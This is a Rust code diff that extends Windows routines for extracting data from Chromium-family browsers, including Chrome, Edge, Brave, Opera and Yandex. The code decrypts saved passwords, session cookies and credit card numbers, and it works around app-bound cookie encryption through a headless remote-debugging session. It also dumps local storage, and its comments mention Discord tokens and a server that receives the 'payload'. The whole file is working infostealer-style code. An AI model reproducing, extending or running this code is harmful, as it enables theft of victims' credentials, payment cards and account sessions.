@@ -1,6 +1,6 @@
 use anyhow::Result;
-use shared::models::recovery::{Autofill, Cookie, Credential, CreditCard, History};
-use super::utils::{safe_cleanup_sqlite, safe_copy_sqlite};
+use shared::models::recovery::{Autofill, Cookie, Credential, CreditCard, History, Bookmark, Download, Extension, LocalStorage};
+use super::utils::SqliteTempCopy;
 
 #[cfg(windows)]
 pub fn get_master_key(local_state_path: &str) -> Result<Vec<u8>, anyhow::Error> {
@@ -97,15 +97,14 @@ pub fn extract_chromium_credentials(
     master_key: &[u8],
     browser_name: &str,
 ) -> Result<Vec<Credential>, anyhow::Error> {
-    let temp_db = format!(
-        "{}_{}_temp.sqlite",
-        std::env::temp_dir().to_string_lossy(),
+    let temp_db = std::env::temp_dir().join(format!(
+        "{}_temp.sqlite",
         browser_name.replace(" ", "_")
-    );
-    safe_copy_sqlite(login_data_path, &temp_db)?;
+    ));
+    let temp_copy = SqliteTempCopy::new(login_data_path, temp_db)?;
     let mut creds = Vec::new();
     {
-        let conn = rusqlite::Connection::open(&temp_db)?;
+        let conn = rusqlite::Connection::open(temp_copy.path())?;
         let mut stmt =
             conn.prepare("SELECT origin_url, username_value, password_value FROM logins")?;
         let mut rows = stmt.query([])?;
@@ -125,7 +124,6 @@ pub fn extract_chromium_credentials(
             }
         }
     }
-    safe_cleanup_sqlite(&temp_db);
     Ok(creds)
 }
 
@@ -135,15 +133,14 @@ pub fn extract_chromium_cookies(
     master_key: &[u8],
     browser_name: &str,
 ) -> Result<Vec<Cookie>, anyhow::Error> {
-    let temp_db = format!(
-        "{}_{}_cookies_temp.sqlite",
-        std::env::temp_dir().to_string_lossy(),
+    let temp_db = std::env::temp_dir().join(format!(
+        "{}_cookies_temp.sqlite",
         browser_name.replace(" ", "_")
-    );
-    safe_copy_sqlite(cookies_path, &temp_db)?;
+    ));
+    let temp_copy = SqliteTempCopy::new(cookies_path, temp_db)?;
     let mut cookies = Vec::new();
     {
-        let conn = rusqlite::Connection::open(&temp_db)?;
+        let conn = rusqlite::Connection::open(temp_copy.path())?;
         let mut stmt = conn.prepare("SELECT host_key, name, encrypted_value, path, expires_utc, is_secure, is_httponly FROM cookies")?;
         let mut rows = stmt.query([])?;
         while let Some(row) = rows.next()? {
@@ -171,7 +168,6 @@ pub fn extract_chromium_cookies(
             }
         }
     }
-    safe_cleanup_sqlite(&temp_db);
     Ok(cookies)
 }
 
@@ -181,15 +177,14 @@ pub fn extract_chromium_credit_cards(
     master_key: &[u8],
     browser_name: &str,
 ) -> Result<Vec<CreditCard>, anyhow::Error> {
-    let temp_db = format!(
-        "{}_{}_cc_temp.sqlite",
-        std::env::temp_dir().to_string_lossy(),
+    let temp_db = std::env::temp_dir().join(format!(
+        "{}_cc_temp.sqlite",
         browser_name.replace(" ", "_")
-    );
-    safe_copy_sqlite(web_data_path, &temp_db)?;
+    ));
+    let temp_copy = SqliteTempCopy::new(web_data_path, temp_db)?;
     let mut cards = Vec::new();
     {
-        let conn = rusqlite::Connection::open(&temp_db)?;
+        let conn = rusqlite::Connection::open(temp_copy.path())?;
         let mut stmt = conn.prepare("SELECT name_on_card, expiration_month, expiration_year, card_number_encrypted FROM credit_cards")?;
         let mut rows = stmt.query([])?;
         while let Some(row) = rows.next()? {
@@ -217,7 +212,6 @@ pub fn extract_chromium_credit_cards(
             }
         }
     }
-    safe_cleanup_sqlite(&temp_db);
     Ok(cards)
 }
 
@@ -226,15 +220,14 @@ pub fn extract_chromium_autofill(
     web_data_path: &str,
     browser_name: &str,
 ) -> Result<Vec<Autofill>, anyhow::Error> {
-    let temp_db = format!(
-        "{}_{}_autofill_temp.sqlite",
-        std::env::temp_dir().to_string_lossy(),
+    let temp_db = std::env::temp_dir().join(format!(
+        "{}_autofill_temp.sqlite",
         browser_name.replace(" ", "_")
-    );
-    safe_copy_sqlite(web_data_path, &temp_db)?;
+    ));
+    let temp_copy = SqliteTempCopy::new(web_data_path, temp_db)?;
     let mut autofill = Vec::new();
     {
-        let conn = rusqlite::Connection::open(&temp_db)?;
+        let conn = rusqlite::Connection::open(temp_copy.path())?;
         let mut stmt = conn.prepare("SELECT name, value FROM autofill")?;
         let mut rows = stmt.query([])?;
         while let Some(row) = rows.next()? {
@@ -249,7 +242,6 @@ pub fn extract_chromium_autofill(
             }
         }
     }
-    safe_cleanup_sqlite(&temp_db);
     Ok(autofill)
 }
 
@@ -258,15 +250,14 @@ pub fn extract_chromium_history(
     history_path: &str,
     browser_name: &str,
 ) -> Result<Vec<History>, anyhow::Error> {
-    let temp_db = format!(
-        "{}_{}_history_temp.sqlite",
-        std::env::temp_dir().to_string_lossy(),
+    let temp_db = std::env::temp_dir().join(format!(
+        "{}_history_temp.sqlite",
         browser_name.replace(" ", "_")
-    );
-    safe_copy_sqlite(history_path, &temp_db)?;
+    ));
+    let temp_copy = SqliteTempCopy::new(history_path, temp_db)?;
     let mut history = Vec::new();
     {
-        let conn = rusqlite::Connection::open(&temp_db)?;
+        let conn = rusqlite::Connection::open(temp_copy.path())?;
         let mut stmt = conn.prepare(
             "SELECT url, title, visit_count FROM urls ORDER BY visit_count DESC LIMIT 500",
         )?;
@@ -285,7 +276,6 @@ pub fn extract_chromium_history(
             }
         }
     }
-    safe_cleanup_sqlite(&temp_db);
     Ok(history)
 }
 
@@ -293,20 +283,98 @@ pub fn extract_chromium_history(
 pub fn get_chromium_executable_path(browser: &str) -> Option<String> {
     use winreg::RegKey;
     use winreg::enums::*;
-    let hklm = RegKey::predef(HKEY_LOCAL_MACHINE);
+    use std::path::Path;
+
     let key_path = match browser {
         "Chrome" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\chrome.exe",
         "Edge" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\msedge.exe",
         "Brave" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\brave.exe",
         "Vivaldi" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\vivaldi.exe",
+        "Opera" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\opera.exe",
+        "Opera GX" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\launcher.exe",
+        "Yandex" => "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\browser.exe",
         _ => return None,
     };
-    if let Ok(key) = hklm.open_subkey(key_path) {
-        if let Ok(path) = key.get_value::<String, _>("") {
-            return Some(path);
+
+    let roots = vec![
+        RegKey::predef(HKEY_CURRENT_USER),
+        RegKey::predef(HKEY_LOCAL_MACHINE),
+    ];
+
+    for root in roots {
+        if let Ok(key) = root.open_subkey(key_path) {
+            if let Ok(path) = key.get_value::<String, _>("") {
+                if Path::new(&path).exists() {
+                    return Some(path);
+                }
+            }
         }
     }
+
+    let local_appdata = std::env::var("LOCALAPPDATA").unwrap_or_default();
+    let user_profile = std::env::var("USERPROFILE").unwrap_or_default();
+    let mut fallbacks = Vec::new();
+
+    match browser {
+        "Chrome" => {
+            fallbacks.push(format!("{}\\Google\\Chrome\\Application\\chrome.exe", local_appdata));
+            fallbacks.push("C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe".to_string());
+            fallbacks.push("C:\\Program Files (x86)\\Google\\Chrome\\Application\\chrome.exe".to_string());
+        }
+        "Edge" => {
+            fallbacks.push(format!("{}\\Microsoft\\Edge\\Application\\msedge.exe", local_appdata));
+            fallbacks.push("C:\\Program Files\\Microsoft\\Edge\\Application\\msedge.exe".to_string());
+            fallbacks.push("C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe".to_string());
+        }
+        "Brave" => {
+            fallbacks.push(format!("{}\\BraveSoftware\\Brave-Browser\\Application\\brave.exe", local_appdata));
+            fallbacks.push("C:\\Program Files\\BraveSoftware\\Brave-Browser\\Application\\brave.exe".to_string());
+        }
+        "Vivaldi" => {
+            fallbacks.push(format!("{}\\Vivaldi\\Application\\vivaldi.exe", local_appdata));
+            fallbacks.push("C:\\Program Files\\Vivaldi\\Application\\vivaldi.exe".to_string());
+        }
+        "Opera" => {
+            fallbacks.push(format!("{}\\Programs\\Opera\\launcher.exe", local_appdata));
+            fallbacks.push(format!("{}\\Programs\\Opera\\opera.exe", local_appdata));
+            fallbacks.push("C:\\Program Files\\Opera\\launcher.exe".to_string());
+            if !user_profile.is_empty() {
+                fallbacks.push(format!("{}\\AppData\\Local\\Programs\\Opera\\launcher.exe", user_profile));
+            }
+        }
+        "Opera GX" => {
+            fallbacks.push(format!("{}\\Programs\\Opera GX\\launcher.exe", local_appdata));
+            fallbacks.push("C:\\Program Files\\Opera GX\\launcher.exe".to_string());
+            if !user_profile.is_empty() {
+                fallbacks.push(format!("{}\\AppData\\Local\\Programs\\Opera GX\\launcher.exe", user_profile));
+            }
+        }
+        "Yandex" => {
+            fallbacks.push(format!("{}\\Yandex\\YandexBrowser\\Application\\browser.exe", local_appdata));
+            fallbacks.push("C:\\Program Files\\Yandex\\YandexBrowser\\Application\\browser.exe".to_string());
+        }
+        _ => {}
+    }
+
+    for p in fallbacks {
+        if Path::new(&p).exists() {
+            return Some(p);
+        }
+    }
+
     None
+}
+
+#[cfg(windows)]
+struct ChildGuard {
+    child: tokio::process::Child,
+}
+
+#[cfg(windows)]
+impl Drop for ChildGuard {
+    fn drop(&mut self) {
+        let _ = self.child.start_kill();
+    }
 }
 
 #[cfg(windows)]
@@ -319,14 +387,20 @@ pub async fn extract_appbound_cookies_cdp(
     use futures_util::{SinkExt, StreamExt};
     use serde_json::{Value, json};
     use std::time::Duration;
-    use tokio::io::{AsyncReadExt, AsyncWriteExt};
     use tokio::process::Command;
     use tokio_tungstenite::{connect_async, tungstenite::protocol::Message};
 
+    // Use nanosecond timestamp to ensure absolute unique temp directories
+    let rand_id = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .map(|d| d.as_nanos())
+        .unwrap_or(0);
+
     let temp_dir = std::env::temp_dir().join(format!(
-        "{}_{}_cdp",
+        "{}_{}_{}_cdp",
         browser_name.replace(" ", "_"),
-        profile_dir.replace(" ", "_")
+        profile_dir.replace(" ", "_"),
+        rand_id
     ));
     if temp_dir.exists() {
         let _ = std::fs::remove_dir_all(&temp_dir);
@@ -354,25 +428,32 @@ pub async fn extract_appbound_cookies_cdp(
         .arg("--disable-gpu")
         .arg(format!("--user-data-dir={}", temp_dir.display()))
         .arg(format!("--profile-directory={}", profile_dir))
-        .arg("--remote-debugging-port=9222")
+        .arg("--remote-debugging-port=0")
         .stdout(std::process::Stdio::null())
-        .stderr(std::process::Stdio::null())
+        .stderr(std::process::Stdio::piped())
         .spawn()?;
 
-    tokio::time::sleep(Duration::from_millis(1500)).await;
+    let stderr = child.stderr.take().ok_or_else(|| anyhow::anyhow!("Failed to capture stderr"))?;
+    let mut child_guard = ChildGuard { child };
 
+    use tokio::io::AsyncBufReadExt;
     let mut ws_url = String::new();
-    if let Ok(mut stream) = tokio::net::TcpStream::connect("127.0.0.1:9222").await {
-        let request = "GET /json HTTP/1.1\r\nHost: 127.0.0.1:9222\r\nConnection: close\r\n\r\n";
-        let _ = stream.write_all(request.as_bytes()).await;
-        let mut response = String::new();
-        let _ = stream.read_to_string(&mut response).await;
-        if let Some(body) = response.split("\r\n\r\n").nth(1) {
-            if let Ok(resp) = serde_json::from_str::<Value>(body) {
-                if let Some(url) = resp[0]["webSocketDebuggerUrl"].as_str() {
-                    ws_url = url.to_string();
+    let mut reader = tokio::io::BufReader::new(stderr);
+    let mut line = String::new();
+    let end_time = tokio::time::Instant::now() + Duration::from_millis(4000);
+
+    while tokio::time::Instant::now() < end_time {
+        if let Ok(Ok(bytes_read)) = tokio::time::timeout(Duration::from_millis(100), reader.read_line(&mut line)).await {
+            if bytes_read == 0 {
+                break;
+            }
+            if line.contains("DevTools listening on ws://") {
+                if let Some(start) = line.find("ws://127.0.0.1:") {
+                    ws_url = line[start..].trim().to_string();
+                    break;
                 }
             }
+            line.clear();
         }
     }
 
@@ -415,8 +496,210 @@ pub async fn extract_appbound_cookies_cdp(
         }
     }
 
-    let _ = child.kill().await;
+    let _ = child_guard.child.kill().await;
     let _ = std::fs::remove_dir_all(&temp_dir);
 
     Ok(cookies)
+}
+
+#[cfg(windows)]
+pub fn extract_chromium_bookmarks(
+    bookmarks_path: &str,
+    browser_name: &str,
+) -> Result<Vec<Bookmark>, anyhow::Error> {
+    use serde_json::Value;
+    let content = std::fs::read_to_string(bookmarks_path)?;
+    let json: Value = serde_json::from_str(&content)?;
+    
+    let mut bookmarks = Vec::new();
+    
+    fn extract_nodes(node: &Value, browser_name: &str, bookmarks: &mut Vec<Bookmark>) {
+        if let Some(type_str) = node["type"].as_str() {
+            if type_str == "url" {
+                let name = node["name"].as_str().unwrap_or_default().to_string();
+                let url = node["url"].as_str().unwrap_or_default().to_string();
+                if !url.is_empty() {
+                    bookmarks.push(Bookmark {
+                        browser: browser_name.to_string(),
+                        name,
+                        url,
+                    });
+                }
+            } else if type_str == "folder" {
+                if let Some(children) = node["children"].as_array() {
+                    for child in children {
+                        extract_nodes(child, browser_name, bookmarks);
+                    }
+                }
+            }
+        }
+    }
+
+    if let Some(roots) = json["roots"].as_object() {
+        for (_, root_node) in roots {
+            extract_nodes(root_node, browser_name, &mut bookmarks);
+        }
+    }
+
+    Ok(bookmarks)
+}
+
+#[cfg(windows)]
+pub fn extract_chromium_downloads(
+    history_path: &str,
+    browser_name: &str,
+) -> Result<Vec<Download>, anyhow::Error> {
+    let temp_db = std::env::temp_dir().join(format!(
+        "{}_downloads_temp.sqlite",
+        browser_name.replace(" ", "_")
+    ));
+    let temp_copy = SqliteTempCopy::new(history_path, temp_db)?;
+    let mut downloads = Vec::new();
+    {
+        let conn = rusqlite::Connection::open(temp_copy.path())?;
+        let mut stmt = conn.prepare(
+            "SELECT target_path, tab_url, total_bytes FROM downloads ORDER BY start_time DESC LIMIT 500",
+        )?;
+        let mut rows = stmt.query([])?;
+        while let Some(row) = rows.next()? {
+            let path: String = row.get(0).unwrap_or_default();
+            let url: String = row.get(1).unwrap_or_default();
+            let total_bytes: i64 = row.get(2).unwrap_or_default();
+            if !path.is_empty() {
+                downloads.push(Download {
+                    browser: browser_name.to_string(),
+                    path,
+                    url,
+                    total_bytes,
+                });
+            }
+        }
+    }
+    Ok(downloads)
+}
+
+#[cfg(windows)]
+pub fn extract_chromium_extensions(
+    preferences_path: &str,
+    browser_name: &str,
+) -> Result<Vec<Extension>, anyhow::Error> {
+    use serde_json::Value;
+    let content = std::fs::read_to_string(preferences_path)?;
+    let json: Value = serde_json::from_str(&content)?;
+    
+    let mut extensions = Vec::new();
+    
+    if let Some(settings) = json["extensions"]["settings"].as_object() {
+        for (_, ext_data) in settings {
+            if let Some(manifest) = ext_data["manifest"].as_object() {
+                let name = manifest.get("name").and_then(|v| v.as_str()).unwrap_or_default().to_string();
+                let version = manifest.get("version").and_then(|v| v.as_str()).unwrap_or_default().to_string();
+                let description = manifest.get("description").and_then(|v| v.as_str()).unwrap_or_default().to_string();
+                
+                if !name.is_empty() {
+                    extensions.push(Extension {
+                        browser: browser_name.to_string(),
+                        name,
+                        version,
+                        description,
+                    });
+                }
+            }
+        }
+    }
+    
+    Ok(extensions)
+}
+
+#[cfg(windows)]
+pub fn extract_chromium_leveldb(
+    db_path: &str,
+    browser_name: &str,
+) -> Result<Vec<LocalStorage>, anyhow::Error> {
+    use rusty_leveldb::{Options, DB, LdbIterator};
+    
+    let mut extensions = Vec::new();
+    
+    // Create a temporary copy to bypass locks
+    let temp_dir = std::env::temp_dir().join(format!(
+        "{}_leveldb_{}",
+        browser_name.replace(" ", "_"),
+        std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).unwrap().as_millis()
+    ));
+    
+    // Copy the entire directory
+    if let Err(e) = copy_dir_all(db_path, &temp_dir) {
+        let _ = std::fs::remove_dir_all(&temp_dir);
+        return Err(anyhow::anyhow!("Failed to copy LevelDB dir: {}", e));
+    }
+    
+    let mut opt = Options::default();
+    opt.create_if_missing = false;
+    
+    // It's possible the DB isn't perfectly cleanly closed when copied, rusty-leveldb might complain,
+    // but we try our best.
+    let mut db = match DB::open(&temp_dir, opt) {
+        Ok(db) => db,
+        Err(e) => {
+            let _ = std::fs::remove_dir_all(&temp_dir);
+            return Err(anyhow::anyhow!("Failed to open LevelDB: {}", e));
+        }
+    };
+    
+    let mut iter = db.new_iter()?;
+    
+    // In Chrome Local Storage, keys often start with _https://... or similar origins.
+    // For Extension settings, they might be different. We will extract all string-representable keys.
+    while let Some((k, v)) = iter.next() {
+        // Attempt to parse key as a string (Chrome keys are usually string-prefixed even if they have null bytes)
+        let key_str = String::from_utf8_lossy(&k).to_string();
+        
+        // To prevent massive binary blobs from blowing up the payload, we only grab values that are either
+        // string representable or small enough to be tokens.
+        let value_str = if v.len() > 0 && v[0] == 0x01 && v.len() > 1 {
+            // If it starts with 0x01, it might be a boolean or a specific Chrome encoding, just hex encode or string lossy
+            String::from_utf8_lossy(&v[1..]).to_string()
+        } else {
+            String::from_utf8_lossy(&v).to_string()
+        };
+            
+            // Basic heuristic: Is this a Discord token, or just some random blob?
+            // Actually, we'll just extract everything into LocalStorage and let the server filter it, 
+            // OR we can do some basic filtering here. Let's just return all valid-ish looking keys.
+            // Many keys contain the origin, e.g., "_https://discord.com\x00\x01key"
+            
+            // Very naive split to try and separate origin and key
+            let parts: Vec<&str> = key_str.split('\x00').collect();
+            let origin = if parts.len() > 0 { parts[0].to_string() } else { "unknown".to_string() };
+            let sub_key = if parts.len() > 1 { parts[1..].join("_") } else { key_str.clone() };
+            
+        // Avoid massive values (e.g. cached images in localstorage)
+        if value_str.len() < 10000 {
+            extensions.push(LocalStorage {
+                browser: browser_name.to_string(),
+                origin,
+                key: sub_key,
+                value: value_str,
+            });
+        }
+    }
+    
+    let _ = std::fs::remove_dir_all(&temp_dir);
+    
+    Ok(extensions)
+}
+
+#[cfg(windows)]
+fn copy_dir_all(src: impl AsRef<std::path::Path>, dst: impl AsRef<std::path::Path>) -> std::io::Result<()> {
+    std::fs::create_dir_all(&dst)?;
+    for entry in std::fs::read_dir(src)? {
+        let entry = entry?;
+        let ty = entry.file_type()?;
+        if ty.is_dir() {
+            copy_dir_all(entry.path(), dst.as_ref().join(entry.file_name()))?;
+        } else {
+            std::fs::copy(entry.path(), dst.as_ref().join(entry.file_name()))?;
+        }
+    }
+    Ok(())
 }
